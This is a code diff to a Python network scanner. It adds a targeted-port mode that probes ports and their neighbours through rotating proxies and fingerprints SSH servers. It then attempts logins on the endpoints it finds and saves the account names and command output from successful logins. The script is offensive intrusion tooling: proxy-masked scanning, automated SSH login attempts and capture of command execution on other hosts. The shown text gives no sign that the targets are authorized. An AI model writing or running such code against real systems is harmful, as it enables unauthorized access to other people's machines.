@@ -56,6 +56,8 @@ INNER_TIMEOUT = float(os.environ.get("INNER_TIMEOUT", "4.0"))
 PASSIVE = float(os.environ.get("PASSIVE_WAIT", "0.6"))
 CONCURRENCY = int(os.environ.get("INNER_CONCURRENCY", "300"))
 MAX_PROBE_PORTS = int(os.environ.get("MAX_PROBE_PORTS", "160"))
+
+TARGET_PORTS = os.environ.get("TARGET_PORTS", "").strip()
 SSH_BANNER = b"SSH-2.0-OpenSSH_10.2p1 Ubuntu-2ubuntu3.8\r\n"
 
 
@@ -253,6 +255,66 @@ def main():
                                  "gate_ok": False,
                                  "elapsed_s": round(time.monotonic() - T0, 1)}
             print("SUMMARY_9272 " + json.dumps(result["summary"], ensure_ascii=False), flush=True)
+            with open(HERE / "scan_9272_result.json", "w") as f:
+                json.dump(result, f, ensure_ascii=False, indent=1)
+            return
+
+        if TARGET_PORTS:
+            # Direct protocol-truth probe of the specific 200_empty sample ports
+            # and their neighbours (intent 9272 step 1), plus passive-bytes check.
+            want = [int(x) for x in TARGET_PORTS.split(",") if x.strip()]
+            expanded = []
+            seen0 = set()
+            for p in want:
+                for q in (p, p - 1, p + 1):
+                    if q not in seen0 and 1 <= q <= 65535:
+                        seen0.add(q)
+                        expanded.append(q)
+            result["target_ports"] = expanded
+            probe_deadline2 = T0 + min(DEADLINE * 0.85, 1200)
+            for idx, port in enumerate(expanded):
+                if time.monotonic() > probe_deadline2:
+                    break
+                rec = None
+                for k in range(len(PROXIES)):
+                    pr = PROXIES[(idx + k) % len(PROXIES)]
+                    rec = probe_proto(port, pr)
+                    if "error" not in rec:
+                        break
+                rec = rec or {"port": port, "error": "no proxy"}
+                result["probes"].append(rec)
+                if rec.get("ssh_ok"):
+                    result["ssh_endpoints"].append({
+                        "port": port,
+                        "banner": [x.get("server_banner") for x in rec.get("ssh_handshakes", []) if x.get("server_banner")],
+                        "host_keys": [x.get("host_key_sha256") for x in rec.get("ssh_handshakes", []) if x.get("host_key_sha256")],
+                    })
+                log({"phase": "probe", "port": port, "ok": "error" not in rec,
+                     "record": json.dumps(rec, ensure_ascii=False)[:600]})
+            if result["ssh_endpoints"]:
+                for ep in result["ssh_endpoints"][:3]:
+                    login_deadline = min(T0 + DEADLINE - 20, time.monotonic() + 240)
+                    res = try_login(ep["port"], login_deadline, result)
+                    for s in res.get("successes", []):
+                        ex = s.get("exec") or {}
+                        if ex.get("real_login"):
+                            result["files"].append({"port": ep["port"],
+                                                    "account": s.get("account"),
+                                                    "exec_stdout": ex.get("stdout", "")[:4000]})
+            summary2 = {
+                "nonce": NONCE, "mode": "target_ports",
+                "elapsed_s": round(time.monotonic() - T0, 1),
+                "gate": result.get("gate"),
+                "probe_n": len(result.get("probes", [])),
+                "ssh_endpoints": result.get("ssh_endpoints", []),
+                "login_successes": [
+                    {"port": x.get("port"), "account": s.get("account"),
+                     "method": s.get("method"), "label": s.get("label")}
+                    for x in result.get("login", []) for s in x.get("successes", [])][:30],
+                "files": result.get("files", []),
+            }
+            result["summary"] = summary2
+            print("SUMMARY_9272 " + json.dumps(summary2, ensure_ascii=False), flush=True)
             with open(HERE / "scan_9272_result.json", "w") as f:
                 json.dump(result, f, ensure_ascii=False, indent=1)
             return
